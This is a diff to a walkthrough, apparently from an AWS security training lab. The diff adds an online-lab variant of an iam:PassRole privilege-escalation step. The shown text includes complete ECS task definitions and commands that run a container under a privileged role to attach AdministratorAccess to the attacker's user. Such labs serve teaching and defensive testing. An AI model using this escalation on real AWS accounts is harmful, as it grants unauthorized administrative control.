@@ -84,6 +84,11 @@ This succeeds because you hold `ecs:CreateCluster` on `*`. The cluster is now re
 
 Here is where `iam:PassRole` is consumed. You register a task definition whose `taskRoleArn` and `executionRoleArn` are both set to `pl-prod-ecs-001-to-admin-target-role`. The container runs a shell one-liner that installs the AWS CLI and calls `iam:AttachUserPolicy` to attach `AdministratorAccess` to your starting user.
 
+> [!ONLINE]
+> **Online labs:** Containers in the online labs environment have no outbound internet access, so the public image in this step will not pull. Substitute the Lab Image value shown in your lab terminal (export it as `LAB_IMAGE`) for `public.ecr.aws/docker/library/alpine:latest` -- it already includes the AWS CLI, so drop the `apk add --no-cache aws-cli` bootstrap from the container command.
+
+**Self-hosted (default):**
+
 ```bash
 TASK_DEFINITION=$(cat <<EOF
 {
@@ -102,6 +107,38 @@ TASK_DEFINITION=$(cat <<EOF
       "command": [
         "sh", "-c",
         "apk add --no-cache aws-cli && aws iam attach-user-policy --user-name pl-prod-ecs-001-to-admin-starting-user --policy-arn arn:aws:iam::aws:policy/AdministratorAccess && echo 'Admin policy attached successfully' && sleep 10"
+      ]
+    }
+  ]
+}
+EOF
+)
+
+aws ecs register-task-definition --cli-input-json "$TASK_DEFINITION" \
+  --query 'taskDefinition.taskDefinitionArn' --output text
+```
+
+**Online labs:**
+
+```bash
+LAB_IMAGE="<the Lab Image value shown in your lab terminal>"
+TASK_DEFINITION=$(cat <<EOF
+{
+  "family": "pl-ecs-001-admin-escalation",
+  "taskRoleArn": "${TARGET_ROLE_ARN}",
+  "executionRoleArn": "${TARGET_ROLE_ARN}",
+  "networkMode": "awsvpc",
+  "requiresCompatibilities": ["FARGATE"],
+  "cpu": "256",
+  "memory": "512",
+  "containerDefinitions": [
+    {
+      "name": "escalation-container",
+      "image": "$LAB_IMAGE",
+      "essential": true,
+      "command": [
+        "sh", "-c",
+        "aws iam attach-user-policy --user-name pl-prod-ecs-001-to-admin-starting-user --policy-arn arn:aws:iam::aws:policy/AdministratorAccess && echo 'Admin policy attached successfully' && sleep 10"
       ]
     }
   ]
@@ -168,11 +205,6 @@ aws ecs describe-tasks \
 
 Once the task is stopped, wait 15 seconds for IAM policy propagation.
 
-### Online Labs vs. Self-Hosted
-
-**Self-hosted (default):** the walkthrough above works exactly as written -- the Fargate task or Batch job pulls its container image straight from the public registry.
-
-**Online labs:** in the online labs environment, containers have no outbound internet access, so public registries such as Docker Hub are unreachable and the image pull fails. Use the pre-built private ECR image that ships with the online lab environment instead -- it already has the AWS CLI installed, so drop any `apk add` / `pip install` bootstrapping from the container command and run the same AWS CLI command directly.
 
 ## Verification
 
